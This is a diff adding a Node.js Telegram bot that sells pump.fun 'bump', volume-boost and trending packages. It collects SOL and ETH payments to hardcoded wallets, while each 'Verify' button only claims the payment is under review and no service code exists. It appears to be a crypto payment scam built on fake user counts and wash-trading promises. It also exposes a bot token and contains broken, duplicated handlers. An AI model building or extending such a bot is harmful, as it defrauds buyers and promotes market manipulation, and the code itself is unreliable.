@@ -1,0 +1,1933 @@
+// bot.js - Full PumpFun Trending Bot
+// Requirements: npm install telegraf telegraf-session-local axios moment
+
+const { Telegraf, Markup } = require('telegraf');
+const LocalSession = require('telegraf-session-local');
+const axios = require('axios');
+const moment = require('moment');
+
+// ==== CONFIG ====
+const BOT_TOKEN = '7698093058:AAE6PHclQbU9hshIJVRUOYZUDClmqlTqcpc'; // Use your actual token
+const BOT_USERNAME = "@pumpfuntrendingpumpsbot";
+const ADMIN_ID = 7998877771;
+
+const bot = new Telegraf(BOT_TOKEN);
+// session stored to session.json in working directory
+bot.use(new LocalSession({ database: 'session.json' }).middleware());
+
+// ===== Monthly Users =====
+let monthlyUsers = 146352;
+function formatNumber(num) {
+  return num.toString().replace(/\B(?=(\d{3})+(?!\d))/g, ",");
+}
+
+// ===== Helper Functions =====
+function getCurrentTimeUTC() {
+  return new Date().toISOString().replace('T', ' ').substring(0, 16);
+}
+
+async function fetchTokenInfo(contractAddress) {
+  try {
+    const res = await axios.get(`https://api.dexscreener.com/latest/dex/search?q=${contractAddress}`);
+    const pair = res.data?.pairs?.[0];
+    if (!pair) return null;
+    const base = pair.baseToken || {};
+    return {
+      name: base.name || 'N/A',
+      symbol: base.symbol || 'N/A',
+      price: pair.priceUsd || 'N/A',
+      marketCap: pair.marketCapUsd || 'N/A',
+      volume24h: pair.volumeUsd || 'N/A',
+      liquidity: (pair.liquidity && (pair.liquidity.usd || pair.liquidity)) || 'N/A',
+      dex: pair.exchangeId || pair.dexId || 'N/A',
+      chain: pair.chainId || 'N/A',
+      url: `https://dexscreener.com/${pair.chainId}/${pair.pairAddress}`
+    };
+  } catch (err) {
+    return null;
+  }
+}
+
+// Forward message to admin helper
+async function forwardToAdmin(ctx, subject, payloadText) {
+  const user = ctx.from || ctx.message?.from;
+  const username = user.username ? `@${user.username}` : 'No username';
+  const userId = user.id || 'Unknown';
+  const messageToAdmin = `
+${subject}
+━━━━━━━━━━━━━━━━━━━━
+User: ${username}
+User ID: ${userId}
+Bot: ${BOT_USERNAME}
+
+${payloadText}
+━━━━━━━━━━━━━━━━━━━━
+Time: ${getCurrentTimeUTC()}
+`;
+  await ctx.telegram.sendMessage(ADMIN_ID, messageToAdmin);
+}
+
+// ===== Main Menu / Welcome Message =====
+bot.start(async (ctx) => {
+  const formattedUsers = formatNumber(monthlyUsers);
+
+  const caption = `🟢 Welcome to PUMPFUN TREND BOT
+
+New to volume bots? No worries — we made it super easy!
+━━━━━━━━━━━━━━
+How it works:
+1️⃣ Select how much Bumps/volume to use.
+2️⃣ Pick how long to run and how Massive you want it.
+3️⃣ Done! Pump.fun Server handles the rest.
+━━━━━━━━━━━━━
+Works on:
+Pumpfun • Raydium • PumpSwap • Moonshot • LetsBonk
+
+From 0.3–0.4–0.5–0.6 SOL bumps boost trend with more visibility.
+━━━━━━━━━━━━━━
+💡 Last updated: ${getCurrentTimeUTC()}`;
+
+  await ctx.replyWithPhoto(
+    { url: 'https://i.postimg.cc/d0rCSkwf/IMG-202...' },
+    {
+      caption: caption,
+      parse_mode: 'Markdown',
+      reply_markup: {
+        inline_keyboard: [
+          [{ text: "⚡️ Start B-Pump", callback_data: "start_bump" }],
+          [
+            { text: "🧪 Volume Boost", callback_data: "volume_boost" },
+            { text: "💹 Trending", callback_data: "trending" }
+          ],
+          [
+            { text: "💰 Balance", callback_data: "balance" },
+            { text: "📊 Stats", callback_data: "stats" }
+          ],
+          [
+            { text: "🔗 Connect Wallet", callback_data: "connect_wallet" },
+            { text: "♻️ Dex Trend", callback_data: "dex_trend" }
+          ],
+          [
+            { text: "⚙️ Withdrawal Request", callback_data: "withdrawal_request" },
+            { text: "💬 Support", callback_data: "support" }
+          ]
+        ]
+      }
+    }
+  );
+});
+
+// ===== START BUMP =====
+// ===== START BUMP SECTION =====
+bot.action('start_bump', async (ctx) => {
+  await ctx.answerCbQuery();
+  await ctx.reply(
+    `🟢The Best and Fastest Trend bot for creating ATH bump orders.
+
+Supported Platform: Pumpfun and Raydium.
+
+Pump-fun BumpBot charges a one-time fee of 0.3-0.6 SOL per token, making it the Fastest and Easiest bump bot ever!
+
+🔔Alert channel: 
+https://t.me/PumpAlert69`,
+    {
+      reply_markup: {
+        inline_keyboard: [
+          [{ text: '🟢0.3 SOL Bump', callback_data: 'bump_0_3' }],
+          [
+            { text: '🟢0.4 SOL Bump', callback_data: 'bump_0_4' },
+            { text: '🟢0.5 SOL Bump', callback_data: 'bump_0_5' }
+          ],
+          [{ text: '🟢0.6 SOL Bump', callback_data: 'bump_0_6' }],
+          [
+            { text: '🔙 Back', callback_data: 'main_menu' },
+            { text: '🔝 Main Menu', callback_data: 'main_menu' }
+          ]
+        ]
+      }
+    }
+  );
+});
+
+// ===== BUMP BOOST HANDLERS =====
+const bumpOptions = {
+  "bump_0_3": { amount: "0.3", image: "https://i.postimg.cc/c4bfm3Tw/IMG-20251025-190417-817.jpg" },
+  "bump_0_4": { amount: "0.4", image: "https://i.postimg.cc/s2RQ64WH/IMG-20251025-203004-386.jpg" },
+  "bump_0_5": { amount: "0.5", image: "https://i.postimg.cc/kMZ5Yy3m/IMG-20251025-203813-435.jpg" },
+  "bump_0_6": { amount: "0.6", image: "https://i.postimg.cc/FKWfr5qD/IMG-20251025-204253-564.jpg" }
+};
+
+// Handle bump package selection
+Object.keys(bumpOptions).forEach(key => {
+  bot.action(key, async (ctx) => {
+    await ctx.answerCbQuery();
+    const { amount } = bumpOptions[key];
+    ctx.session.userState = { step: "awaiting_ca", bumpAmount: amount };
+
+    await ctx.replyWithMarkdown(`🟢Ordering *${amount}* Bump Boost…..
+
+📄 *Enter Contract Address (CA)*
+Please enter the Contract Address (CA) of your project:`, {
+      reply_markup: {
+        inline_keyboard: [[{ text: "❌ Cancel", callback_data: "cancel" }]]
+      }
+    });
+  });
+});
+
+// ===== CANCEL ACTION =====
+//bot.action('cancel', async (ctx) => {
+//  await ctx.answerCbQuery();
+//  if (ctx.session.userState) {
+//    delete ctx.session.userState;
+//  }
+//  await ctx.reply("❌ Action cancelled.", {
+//    reply_markup: {
+//      inline_keyboard: [
+//        [Markup.button.callback('🔝 Main Menu', 'main_menu')]
+//      ]
+//    }
+//  });
+
+// ===== MAIN MESSAGE HANDLER (UNIFIED) =====
+bot.on('message', async (ctx) => {
+  const text = ctx.message.text?.trim();
+  if (!text) return;
+
+  // Handle CA input for bump orders
+  if (ctx.session.userState && ctx.session.userState.step === "awaiting_ca") {
+    try {
+      const tokenInfo = await fetchTokenInfo(text);
+      if (!tokenInfo) {
+        return ctx.reply("❌ Invalid contract address or token not found.");
+      }
+
+      ctx.session.userState.step = "confirm_project";
+      ctx.session.userState.tokenInfo = tokenInfo;
+      ctx.session.userState.contractAddress = text;
+
+await ctx.reply(
+  `Please confirm project details:\n\n` +
+  `Token: ${tokenInfo.name} (${tokenInfo.symbol})\n` +
+  `Price: $${tokenInfo.price}\n` +
+  `Market Cap: $${tokenInfo.marketCap}`,
+  {
+    reply_markup: {
+      inline_keyboard: [
+        [{ text: "✅ Confirm", callback_data: "confirm_project" }],
+        [{ text: "🔙 Back", callback_data: "cancel" }]
+      ]
+    }
+  }
+);
+    } catch (err) {
+      console.error(err);
+      ctx.reply("⚠️ Error fetching token data. Please try again.");
+    }
+    return;
+  }
+
+  // Add other message handlers here as needed...
+});
+
+// ===== CONFIRM PROJECT =====
+bot.action('confirm_project', async (ctx) => {
+  await ctx.answerCbQuery();
+  const userState = ctx.session.userState;
+  
+  if (!userState || !userState.tokenInfo) {
+    return ctx.reply("Session expired. Please start over.");
+  }
+
+  const bumpOption = Object.values(bumpOptions).find(opt => opt.amount === userState.bumpAmount);
+  
+  await ctx.replyWithPhoto(
+    { url: bumpOption.image },
+    {
+      caption: `✅ Token Successfully Added✅\n\n⚡️ Bump boost of ${userState.bumpAmount} SOL confirmed\n\nToken: ${userState.tokenInfo.name}\n\none last step:Payment required
+⏰ Please complete the one time fee payment of ${userState.bumpAmount} SOL to the following wallet address
+
+Wallet:*
+\`7vmXxn2J8DdGGTGX1S6UTF11gjLqjmHaSi2edEEBArqy\`
+_(Tap to copy)_
+
+Once payment has been completed within the given timeframe, kindly click below to verify your payment with your TX•`,
+      parse_mode: "Markdown",
+      reply_markup: {
+        inline_keyboard: [
+          [{ text: "✅ Verify", callback_data: "verify_payment" }]
+        ]
+      }
+    }
+  );
+
+  ctx.session.userState.step = "awaiting_payment";
+});
+
+// ===== VERIFY PAYMENT =====
+bot.action('verify_payment', async (ctx) => {
+  await ctx.answerCbQuery();
+
+  // First message
+  await ctx.reply("💬 Your payment is being reviewed. Kindly wait 5 minutes for the confirmation to reflect.");
+
+  // Second message
+  await ctx.reply(
+    "*⚠️ Please Note:* If your payment is not confirmed within 5 minutes, kindly navigate to the Menu and submit a withdrawal request.",
+    {
+      parse_mode: "Markdown",
+      reply_markup: {
+        inline_keyboard: [
+          [{ text: "🔝 Main Menu", callback_data: "main_menu" }]
+        ]
+      }
+    }
+  );
+});
+  // Clear user state
+
+// ===== ===== ===== =====
+// ===== START BUMP =====
+// ===== ===== =====
+const volumePackages = {
+  "vol_iron": {
+    name: "⛓️Iron Boost Package",
+    sol: "1.2",
+    volume: "$60,200",
+    image: "https://i.postimg.cc/DfNvp1Pc/IMG-20251030-111648-997.jpg"
+  },
+  "vol_bronze": {
+    name: "🥉Bronze Boost Package",
+    sol: "3",
+    volume: "$152,000",
+    image: "https://i.postimg.cc/hvVK75Q9/IMG-20251025-234105-682.jpg"
+  },
+  "vol_silver": {
+    name: "🥈Silver Boost Package",
+    sol: "5.5",
+    volume: "$666,000",
+    image: "https://i.postimg.cc/BQg09DTq/IMG-20251025-233316-271.jpg"
+  },
+  "vol_gold": {
+    name: "🥇Gold Boost Package",
+    sol: "7.5",
+    volume: "$932,000",
+    image: "https://i.postimg.cc/dtnzSFFQ/IMG-20251030-113721-516.jpg"
+  },
+  "vol_platinum": {
+    name: "🪙Platinum Boost Package",
+    sol: "10",
+    volume: "$1,400,000",
+    image: "https://i.postimg.cc/7LztD8F6/IMG-20251030-114245-935.jpg"
+  },
+  "vol_diamond": {
+    name: "💎Diamond Boost Package",
+    sol: "15",
+    volume: "$2,400,000",
+    image: "https://i.postimg.cc/2Sb2FNSC/IMG-20251030-114359-602.jpg"
+  }
+};
+
+// When user clicks "🧪 Volume Boost"
+bot.action("volume_boost", async (ctx) => {
+  await ctx.replyWithPhoto(
+    "https://i.postimg.cc/hPwXmHYz/IMG-20251030-105314-989.jpg",
+    {
+      caption:
+        "Choose the desired Volume Boost package:\n\n🧪Iron Package - $60,200 Volume\n🧪Bronze Package - $152,000 Volume\n🧪Silver Package - $666,000 Volume\n🧪Gold Package - $932,000 Volume\n🧪Platinum Package - $1,400,000 Volume\n🧪Diamond Package - $2,400,000 Volume\n\nVolume booster is a mass system of boosting your token radically with no slow bumps motion, and outcome of realized ATH (Market Cap)📊\n\nPlease select your package below:",
+      reply_markup: {
+        inline_keyboard: [
+          [
+            { text: "1.2 Sol - Iron⛓", callback_data: "vol_iron" },
+            { text: "3 Sol - Bronze🥉", callback_data: "vol_bronze" }
+          ],
+          [
+            { text: "5.5 Sol - Silver🥈", callback_data: "vol_silver" },
+            { text: "7.5 Sol - Gold🥇", callback_data: "vol_gold" }
+          ],
+          [
+            { text: "10 Sol - Platinum🪙", callback_data: "vol_platinum" },
+            { text: "15 Sol - Diamond💎", callback_data: "vol_diamond" }
+          ],
+          [
+            { text: "🔙 Back", callback_data: "cancel" },
+            { text: "🔝 Main Menu", callback_data: "back_main" }
+          ]
+        ]
+      }
+    }
+  );
+});
+
+// When user picks a volume package
+Object.keys(volumePackages).forEach(key => {
+  bot.action(key, async (ctx) => {
+    const pkg = volumePackages[key];
+    const chatId = ctx.chat.id;
+
+    userStates[chatId] = { step: "awaiting_vol_ca", package: pkg };
+
+    await ctx.replyWithMarkdown(`🟢Ordering *${pkg.Sol}* VolumeBoost…..
+
+📄 *Enter Contract Address (CA)*
+Please enter the Contract Address (CA) of your project:`, {
+        reply_markup: {
+          inline_keyboard: [[{ text: "❌ Cancel", callback_data: "cancel" }]]
+        }
+      }
+    );
+  }
+);
+
+// Handle contract address input
+bot.on("message", async (ctx) => {
+  const chatId = ctx.chat.id;
+  const text = ctx.message.text?.trim();
+  const state = userStates[chatId];
+  if (!state) return;
+
+  if (state.step === "awaiting_vol_ca") {
+    try {
+      const response = await fetch(
+        `https://api.dexscreener.com/latest/dex/tokens/${text}`
+      );
+      const data = await response.json();
+
+      if (!data || !data.pairs || data.pairs.length === 0)
+        return ctx.reply("❌ Invalid Contract Address. Please try again.");
+
+      const tokenInfo = data.pairs[0].baseToken;
+      userStates[chatId].step = "confirm_vol_project";
+      userStates[chatId].tokenInfo = tokenInfo;
+
+      await ctx.reply(
+        `Please confirm these project details are correct before proceeding.\n\n*Token:* ${tokenInfo.name}\n*Symbol:* ${tokenInfo.symbol}`,
+        {
+          parse_mode: "Markdown",
+          reply_markup: {
+            inline_keyboard: [
+              [
+                { text: "✅ Confirm", callback_data: "confirm_vol_project" },
+                { text: "🔙 Back", callback_data: "cancel" }
+              ]
+            ]
+          }
+        }
+      );
+    } catch (e) {
+      console.error(e);
+      ctx.reply("⚠️ Error fetching token data. Try again later.");
+    }
+  }
+});
+
+// Confirm project details
+bot.action("confirm_vol_project", async (ctx) => {
+  const chatId = ctx.chat.id;
+  const state = userStates[chatId];
+  if (!state || !state.package) return;
+
+  const { package: pkg } = state;
+  userStates[chatId].step = "awaiting_vol_payment";
+
+  await ctx.replyWithPhoto(pkg.image, {
+    caption: `🧪Volume Boost Confirmed\n\n📊 *Package Details*\n• Package: ${pkg.name}\n• Estimated Volume: ${pkg.volume}\n• Price: ${pkg.sol} SOL\n\n🟢 Final Step: Payment\n\nPlease complete a one-time payment of *${pkg.sol} SOL* to the wallet below:\n\nWallet\n7vmXxn2J8DdGGTGX1S6UTF11gjLqjmHaSi2edEEBArqy\n(Click to copy)\n\n📝 Once payment is been completed within the given timeframe, kindly click below to verify your Payment with your TX•`,
+    parse_mode: "Markdown",
+    reply_markup: {
+      inline_keyboard: [[{ text: "✅ Verify", callback_data: "verify_vol_payment" }]]
+    }
+  });
+});
+
+// Verify payment
+bot.action("verify_vol_payment", async (ctx) => {
+  const chatId = ctx.chat.id;
+  await ctx.reply(
+    "💬 *Your payment is being reviewed. Kindly wait 5 minutes for the confirmation to reflect.*",
+    {
+      parse_mode: "Markdown",
+      reply_to_message_id: ctx.callbackQuery.message.message_id
+    }
+  );
+
+  await ctx.reply(
+    "*Please Note:*  If your payment is not confirmed within 5 minutes, kindly navigate to the Menu and submit a withdrawal request.",
+    {
+      parse_mode: "Markdown",
+      reply_markup: {
+        inline_keyboard: [[{ text: "🔝 Main Menu", callback_data: "back_main" }]]
+      }
+    }
+  );
+
+  delete userStates[chatId];
+});
+
+
+// 💹 Trending Section
+bot.action('trending', async (ctx) => {
+  const trendingPhoto = 'https://i.postimg.cc/mrdWnFH9/IMG-20251030-115454-714.jpg';
+  const trendingText = `💹 *Ready to boost your project's visibility?*  
+
+Trending offers guaranteed exposure, increased attention through milestone and uptrend alerts, and much more!  
+
+🟢 *A paid boost guarantees you a spot in our daily livestream (AMA)!*  
+
+➔ Please choose SOL Trending or Pump Fun Trending to start:`;
+
+  const keyboard = {
+    inline_keyboard: [
+      [{ text: '🟢 SOL Trend', callback_data: 'sol_trend' }],
+      [
+        { text: '🔵 ETH Trend', callback_data: 'eth_trend' },
+        { text: '💊 Pumpfun Trend', callback_data: 'pumpfun_trend' }
+      ],
+      [
+        { text: '🔙 Back', callback_data: 'back_main' },
+        { text: '🔝 Main Menu', callback_data: 'main_menu' }
+      ]
+    ]
+  };
+
+  await ctx.replyWithPhoto({ url: trendingPhoto }, { caption: trendingText, parse_mode: 'Markdown', reply_markup: keyboard });
+});
+
+// 🟢 SOL Trend Section
+bot.action('sol_trend', async (ctx) => {
+  const text = `🟢 *Discover the Power of Trending!*
+
+Ready to boost your project's visibility? Trending offers guaranteed exposure, increased attention through milestone and uptrend alerts, and much more!
+
+🟢 *A paid boost guarantees you a spot in our daily livestream (AMA)!*
+
+➔ Please choose SOL Trending or Pump Fun Trending to start:
+---
+`;
+
+  const keyboard = {
+    inline_keyboard: [
+      [{ text: '🔻 TOP 6 🔻', callback_data: 'no_action' }],
+      [
+        { text: '⏳ 5 Hours | 2 SOL', callback_data: 'sol_5hr' },
+        { text: '⏳ 7 Hours | 3.5 SOL', callback_data: 'sol_7hr' }
+      ],
+      [
+        { text: '⏳ 12 Hours | 7 SOL', callback_data: 'sol_12hr' },
+        { text: '⏳ 18 Hours | 10 SOL', callback_data: 'sol_18hr' }
+      ],
+      [
+        { text: '⏳ 24 Hours | 15 SOL', callback_data: 'sol_24hr' },
+        { text: '⏳ 32 Hours | 22 SOL', callback_data: 'sol_32hr' }
+      ],
+      [
+        { text: '🔙 Back', callback_data: 'trending' },
+        { text: '🔝 Main Menu', callback_data: 'main_menu' }
+      ]
+    ]
+  };
+
+  await ctx.replyWithMarkdown(text, { reply_markup: keyboard });
+});
+
+// 💹 SOL Trend Duration Handlers
+const solDurations = {
+  sol_5hr: { label: '⏳ 5 Hours | 2 SOL', amount: '2 SOL' },
+  sol_7hr: { label: '⏳ 7 Hours | 3.5 SOL', amount: '3.5 SOL' },
+  sol_12hr: { label: '⏳ 12 Hours | 7 SOL', amount: '7 SOL' },
+  sol_18hr: { label: '⏳ 18 Hours | 10 SOL', amount: '10 SOL' },
+  sol_24hr: { label: '⏳ 24 Hours | 15 SOL', amount: '15 SOL' },
+  sol_32hr: { label: '⏳ 32 Hours | 22 SOL', amount: '22 SOL' },
+};
+
+for (const [key, pkg] of Object.entries(solDurations)) {
+  bot.action(key, async (ctx) => {
+    ctx.session = ctx.session || {};
+    ctx.session.currentOrder = key;
+    await ctx.replyWithMarkdown(`🟢Ordering *${pkg.amount}* Trending Boost…..
+
+📄 *Enter Contract Address (CA)*  
+Please enter the Contract Address (CA) of your project:`, {
+      reply_markup: {
+        inline_keyboard: [[{ text: '❌ Cancel', callback_data: 'cancel' }]]
+      }
+    });
+  });
+}
+
+// 🟢 Handle user entering Contract Address for SOL Trend
+bot.on('text', async (ctx) => {
+  ctx.session = ctx.session || {};
+  const order = ctx.session.currentOrder;
+
+  // Stop if no active SOL trend order
+  if (!order || !solDurations[order]) return;
+
+  const ca = ctx.message.text.trim();
+
+  // Dexscreener API fetch
+  try {
+    const res = await axios.get(`https://api.dexscreener.com/latest/dex/tokens/${ca}`);
+    const data = res.data.pairs ? res.data.pairs[0] : null;
+
+    if (!data) {
+      return ctx.reply('❌ Invalid or unsupported token CA. Please try again.');
+    }
+
+    ctx.session.token = {
+      name: data.baseToken.symbol,
+      pair: data.url,
+      price: data.priceUsd ? `$${parseFloat(data.priceUsd).toFixed(4)}` : 'N/A'
+    };
+
+    const tokenInfo = `📊 *Token Details:*
+• *Name:* ${ctx.session.token.name}
+• *Price:* ${ctx.session.token.price}
+• [View on Dexscreener](${ctx.session.token.pair})`;
+
+    await ctx.replyWithMarkdown(tokenInfo, {
+      reply_markup: {
+        inline_keyboard: [
+          [
+            { text: '✅ Confirm', callback_data: 'confirm_sol_trend' },
+            { text: '🔙 Back', callback_data: 'sol_trend' }
+          ]
+        ]
+      }
+    });
+
+  } catch (err) {
+    console.error(err);
+    ctx.reply('⚠️ Error fetching token details. Please check the CA and try again.');
+  }
+});
+
+
+// 🧾 Confirm SOL Trend Order
+bot.action('confirm_sol_trend', async (ctx) => {
+  ctx.session = ctx.session || {};
+  const order = solDurations[ctx.session.currentOrder];
+  const token = ctx.session.token;
+
+  if (!order || !token) return ctx.reply('⚠️ Session expired. Please start again.');
+
+  const text = `💹 *Trending Boost Order Confirmed*
+
+🧾 *Package Details:*
+• *Duration:* ${order.label}
+• *Token:* ${token.name}
+• *Price:* ${order.amount}
+
+🟢 *Final Step: Payment*
+
+Please complete a one-time payment of *${order.amount}* to the wallet below:
+
+\`7vmXxn2J8DdGGTGX1S6UTF11gjLqjmHaSi2edEEBArqy\`
+(Tap to copy)
+
+📝 Once payment is completed, reply with your TX link below.`;
+
+  await ctx.replyWithMarkdown(text, {
+    reply_markup: {
+      inline_keyboard: [[{ text: '❌ Cancel', callback_data: 'cancel' }]]
+    }
+  });
+
+  ctx.session.awaitingTx = true;
+});
+
+
+// 💰 Handle TX submission
+bot.on('text', async (ctx) => {
+  ctx.session = ctx.session || {};
+  if (!ctx.session.awaitingTx) return;
+
+  const tx = ctx.message.text.trim();
+  ctx.session.tx = tx;
+
+  await ctx.replyWithMarkdown('Click here to verify 👇', {
+    reply_markup: {
+      inline_keyboard: [[{ text: '✅ Verify', callback_data: 'verify_sol_trend' }]]
+    }
+  });
+
+  ctx.session.awaitingTx = false;
+});
+
+// ✅ Verify Payment
+bot.action('verify_sol_trend', async (ctx) => {
+  await ctx.replyWithMarkdown(`> Your payment is being reviewed. Kindly wait 5 minutes for the confirmation to reflect.`);
+
+  await ctx.replyWithMarkdown(`*Please Note:*  
+If your payment is not confirmed within 5 minutes, kindly navigate to the Menu and submit a withdrawal request.`, {
+    reply_markup: {
+      inline_keyboard: [[{ text: '🔝 Main Menu', callback_data: 'main_menu' }]]
+    }
+  });
+
+  // Clear session
+  ctx.session = {};
+});
+
+// 🔵 ETH Trend Menu
+bot.action('eth_trend', async (ctx) => {
+  const text = `🔵 *ETH Trending Packages*
+
+Choose your desired ETH trending package:`;
+
+  const keyboard = {
+    inline_keyboard: [
+      [{ text: '⏳ 24 Hours | $100', callback_data: 'eth_100' }],
+      [{ text: '⏳ 48 Hours | $200', callback_data: 'eth_200' }],
+      [{ text: '⏳ 72 Hours | $300', callback_data: 'eth_300' }],
+      [
+        { text: '🔙 Back', callback_data: 'trending' },
+        { text: '🔝 Main Menu', callback_data: 'main_menu' }
+      ]
+    ]
+  };
+
+  await ctx.replyWithMarkdown(text, { reply_markup: keyboard });
+});
+
+// ==========================
+// 🔵 ETH TREND FLOW
+// ==========================
+
+const ethPackages = {
+  'eth_100': { label: '24 Hours | $100', amount: '$100', wallet: '0xdada8eda698b0a4ceac512fcfdad78c9918f0838' },
+  'eth_200': { label: '48 Hours | $200', amount: '$200', wallet: '0xdada8eda698b0a4ceac512fcfdad78c9918f0838' },
+  'eth_300': { label: '72 Hours | $300', amount: '$300', wallet: '0xdada8eda698b0a4ceac512fcfdad78c9918f0838' }
+};
+
+
+// Handle user selecting ETH trend package
+Object.keys(ethPackages).forEach(key => {
+  bot.action(key, async (ctx) => {
+    const pkg = ethPackages[key];
+    ctx.session = ctx.session || {};
+    ctx.session.currentOrder = key;
+
+    await ctx.replyWithMarkdown(`🟢Ordering ${pkg.amount} Trending Boost…..
+
+📄 *Enter Contract Address (CA)*
+Please enter the Contract Address (CA) of your project:`, {
+      reply_markup: {
+        inline_keyboard: [[{ text: '❌ Cancel', callback_data: 'cancel' }]]
+      }
+    });
+  });
+});
+
+
+// 🔹 Handle user entering Contract Address for ETH Trend
+bot.on('text', async (ctx) => {
+  ctx.session = ctx.session || {};
+  const order = ctx.session.currentOrder;
+  if (!order || !ethPackages[order]) return;
+
+  const ca = ctx.message.text.trim();
+
+  try {
+    const res = await axios.get(`https://api.dexscreener.com/latest/dex/tokens/${ca}`);
+    const data = res.data.pairs ? res.data.pairs[0] : null;
+
+    if (!data) {
+      return ctx.reply('❌ Invalid or unsupported token CA. Please try again.');
+    }
+
+    ctx.session.token = {
+      name: data.baseToken.symbol,
+      pair: data.url,
+      price: data.priceUsd ? `$${parseFloat(data.priceUsd).toFixed(4)}` : 'N/A'
+    };
+
+    const tokenInfo = `📊 *Token Details:*
+• *Name:* ${ctx.session.token.name}
+• *Price:* ${ctx.session.token.price}
+• [View on Dexscreener](${ctx.session.token.pair})`;
+
+    await ctx.replyWithMarkdown(tokenInfo, {
+      reply_markup: {
+        inline_keyboard: [
+          [
+            { text: '✅ Confirm', callback_data: 'confirm_eth_trend' },
+            { text: '🔙 Back', callback_data: 'eth_trend' }
+          ]
+        ]
+      }
+    });
+
+  } catch (err) {
+    console.error(err);
+    ctx.reply('⚠️ Error fetching token details. Please check the CA and try again.');
+  }
+});
+
+
+// 🔵 Confirm ETH Trend
+bot.action('confirm_eth_trend', async (ctx) => {
+  ctx.session = ctx.session || {};
+  const order = ethPackages[ctx.session.currentOrder];
+  const token = ctx.session.token;
+
+  if (!order || !token) return ctx.reply('⚠️ Session expired. Please start again.');
+
+  const text = `🗒
+🔵 *ETH Trending Confirmed*
+
+✅ *ETH Trending Package Added.*
+
+📊 *Package Details*
+• *Package:* ${order.label}
+• *Token:* ${token.name}
+• *Price:* ${order.amount}
+
+🟢 *Final Step: Payment*
+
+Please complete payment of *${order.amount}* to the wallet below:
+
+\`${order.wallet}\`
+
+Once payment is completed, reply with your TX link below.`;
+
+  await ctx.replyWithMarkdown(text, {
+    reply_markup: {
+      inline_keyboard: [[{ text: '❌ Cancel', callback_data: 'cancel' }]]
+    }
+  });
+
+  ctx.session.awaitingTx = true;
+});
+
+
+// 💰 Handle TX for ETH Trend
+bot.on('text', async (ctx) => {
+  ctx.session = ctx.session || {};
+  if (!ctx.session.awaitingTx) return;
+
+  const tx = ctx.message.text.trim();
+  ctx.session.tx = tx;
+
+  await ctx.replyWithMarkdown('Click here to verify 👇', {
+    reply_markup: {
+      inline_keyboard: [[{ text: '✅ Verify', callback_data: 'verify_eth_trend' }]]
+    }
+  });
+
+  ctx.session.awaitingTx = false;
+});
+
+
+// ✅ Verify ETH Trend Payment
+bot.action('verify_eth_trend', async (ctx) => {
+  await ctx.replyWithMarkdown(`> Your payment is being reviewed. Kindly wait 5 minutes for the confirmation to reflect.`);
+
+  await ctx.replyWithMarkdown(`*Please Note:*  
+If your payment is not confirmed within 5 minutes, kindly navigate to the Menu and submit a withdrawal request.`, {
+    reply_markup: {
+      inline_keyboard: [[{ text: '🔝 Main Menu', callback_data: 'main_menu' }]]
+    }
+  });
+
+  ctx.session = {};
+});
+
+// ==========================
+// 💊 PUMPFUN TREND FLOW
+// ==========================
+
+bot.action('pumpfun_trend', async (ctx) => {
+  const imageUrl = 'https://i.postimg.cc/y8dPPg7q/IMG-20251030-131958-136.jpg';
+
+  await ctx.replyWithPhoto(imageUrl, {
+    caption: `💊*PUMP.FUN TRENDING*💊
+
+💡THE BEST TRENDING IN THE BOT SECTION, DON'T MISS THE OPPORTUNITY TO GET *12 HOURS FREE SOLANA TRENDING* ONCE YOU PURCHASE IT.`,
+    parse_mode: 'Markdown',
+    reply_markup: {
+      inline_keyboard: [
+        [{ text: '💊 P.F.T - 30 SOL', callback_data: 'pft_30' }],
+        [
+          { text: '🔙 Back', callback_data: 'trending' },
+          { text: '🔝 Main Menu', callback_data: 'main_menu' }
+        ]
+      ]
+    }
+  });
+});
+
+
+// 🟢 30 SOL P.F.T Package
+bot.action('pft_30', async (ctx) => {
+  ctx.session = ctx.session || {};
+  ctx.session.currentOrder = 'pft_30';
+
+  await ctx.replyWithMarkdown(`🟢Ordering *30 SOL* Trending Boost…..
+
+📄 *Enter Contract Address (CA)*
+Please enter the Contract Address (CA) of your project:`, {
+    reply_markup: {
+      inline_keyboard: [[{ text: '❌ Cancel', callback_data: 'cancel' }]]
+    }
+  });
+});
+
+
+// 💊 Handle CA input for Pumpfun Trend
+bot.on('text', async (ctx) => {
+  ctx.session = ctx.session || {};
+  if (ctx.session.currentOrder !== 'pft_30') return;
+
+  const ca = ctx.message.text.trim();
+
+  try {
+    const res = await axios.get(`https://api.dexscreener.com/latest/dex/tokens/${ca}`);
+    const data = res.data.pairs ? res.data.pairs[0] : null;
+
+    if (!data) {
+      return ctx.reply('❌ Invalid or unsupported token CA. Please try again.');
+    }
+
+    ctx.session.token = {
+      name: data.baseToken.symbol,
+      pair: data.url,
+      price: data.priceUsd ? `$${parseFloat(data.priceUsd).toFixed(4)}` : 'N/A'
+    };
+
+    const tokenInfo = `📊 *Token Details:*
+• *Name:* ${ctx.session.token.name}
+• *Price:* ${ctx.session.token.price}
+• [View on Dexscreener](${ctx.session.token.pair})`;
+
+    await ctx.replyWithMarkdown(tokenInfo, {
+      reply_markup: {
+        inline_keyboard: [
+          [
+            { text: '✅ Confirm', callback_data: 'confirm_pft' },
+            { text: '🔙 Back', callback_data: 'pumpfun_trend' }
+          ]
+        ]
+      }
+    });
+
+  } catch (err) {
+    console.error(err);
+    ctx.reply('⚠️ Error fetching token details. Please check the CA and try again.');
+  }
+});
+
+
+// 💊 Confirm Pumpfun Trend
+bot.action('confirm_pft', async (ctx) => {
+  ctx.session = ctx.session || {};
+  const token = ctx.session.token;
+
+  if (!token) return ctx.reply('⚠️ Session expired. Please start again.');
+
+  const text = `💹*Trending Boost Order Confirmed*
+
+One last Step: *Payment Required*
+
+⏰ Please complete the one time fee payment of *30 SOL* to the following wallet address:
+
+\`7vmXxn2J8DdGGTGX1S6UTF11gjLqjmHaSi2edEEBArqy\`
+(Tap to copy)
+
+Once Payment is completed, kindly reply below with your TX link.`;
+
+  await ctx.replyWithMarkdown(text, {
+    reply_markup: {
+      inline_keyboard: [[{ text: '❌ Cancel', callback_data: 'cancel' }]]
+    }
+  });
+
+  ctx.session.awaitingTx = true;
+});
+
+
+// 💰 Handle TX for Pumpfun Trend
+bot.on('text', async (ctx) => {
+  ctx.session = ctx.session || {};
+  if (!ctx.session.awaitingTx) return;
+
+  const tx = ctx.message.text.trim();
+  ctx.session.tx = tx;
+
+  await ctx.replyWithMarkdown('Click here to verify 👇', {
+    reply_markup: {
+      inline_keyboard: [[{ text: '✅ Verify', callback_data: 'verify_pft' }]]
+    }
+  });
+
+  ctx.session.awaitingTx = false;
+});
+
+
+// ✅ Verify Pumpfun Payment
